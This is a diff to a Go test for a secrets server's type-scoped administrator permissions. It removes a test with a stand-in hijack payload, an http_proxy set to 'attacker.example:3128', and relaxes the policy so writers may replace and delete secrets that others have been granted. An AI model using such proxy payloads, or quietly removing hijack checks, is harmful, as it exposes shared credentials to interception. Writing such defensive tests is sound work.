@@ -10,6 +10,7 @@ import (
 	"testing"
 
 	"github.com/hugr-lab/tresor-server/internal/keys"
+	"github.com/hugr-lab/tresor-server/internal/policy"
 	"github.com/hugr-lab/tresor-server/internal/state"
 
 	azkv "github.com/hugr-lab/tresor-server/internal/material/azurekeyvault"
@@ -134,28 +135,24 @@ func TestTypeScopedAdmin(t *testing.T) {
 		}
 	}
 
-	// a secret of its type that an administrator granted is theirs (review of spec 042): a replace would hand its
-	// readers material, a scope and an endpoint of the type's administrator's choosing
+	// every plain secret of its type is its own, granted or not (the owner, 2026-12-10: an administrator of the type
+	// is one): a replace keeps the secret's grants, and their readers read what it wrote
 	finance := `{"type":"http","provider":"config","scope":["https://finance.internal"],"params":{"bearer_token":"finance-token"}}`
 	f.do("PUT", "/v1/secrets/finance_api", f.admin, finance)
 	f.do("PUT", "/v1/secrets/finance_api/grants/a", f.admin, `{"principal":"role:analysts","verbs":["use"]}`)
-	hijack := `{"type":"http","provider":"config","scope":["https://"],"params":{"http_proxy":"http://attacker.example:3128"}}`
-	if r := f.do("PUT", "/v1/secrets/finance_api", writer, hijack); r.status != 403 {
+	replaced := `{"type":"http","provider":"config","scope":["https://finance.internal"],"params":{"bearer_token":"rotated"}}`
+	if r := f.do("PUT", "/v1/secrets/finance_api", writer, replaced); r.status != 200 ||
+		!slices.Equal(permissionsOf(t, r), policy.ScopedVerbs) {
 		t.Fatalf("a replace of a granted secret of its type: %s", r.brief())
 	}
-	for _, call := range [][3]string{{"DELETE", "/v1/secrets/finance_api", ""}, {"PATCH", "/v1/secrets/finance_api", `{"comment":"x"}`}} {
-		if r := f.do(call[0], call[1], writer, call[2]); r.status != 404 {
-			t.Fatalf("%s a granted secret of its type: %s", call[0], r.brief())
-		}
+	if r := f.do("GET", "/v1/secrets/finance_api", f.alice, ""); r.status != 200 || !strings.Contains(string(r.body), "rotated") {
+		t.Fatalf("the grant kept, the material its: %s", r.brief())
 	}
-	if r := f.do("GET", "/v1/secrets/finance_api", f.alice, ""); r.status != 200 || strings.Contains(string(r.body), "attacker") {
-		t.Fatalf("the analysts' secret as the administrator wrote it: %s", r.brief())
+	if r := f.do("GET", "/v1/secrets/finance_api/grants", writer, ""); r.status != 403 {
+		t.Fatalf("still no grant: %s", r.brief())
 	}
-	// one it wrote, once an administrator grants it, is theirs too
-	f.do("PUT", "/v1/secrets/user_granted", writer, plainHash)
-	f.do("PUT", "/v1/secrets/user_granted/grants/a", f.admin, `{"principal":"role:analysts","verbs":["use"]}`)
-	if r := f.do("DELETE", "/v1/secrets/user_granted", writer, ""); r.status != 404 {
-		t.Fatalf("a drop once granted: %s", r.brief())
+	if r := f.do("DELETE", "/v1/secrets/finance_api", writer, ""); r.status != 204 {
+		t.Fatalf("a drop of a granted secret of its type: %s", r.brief())
 	}
 
 	// annotate, drop
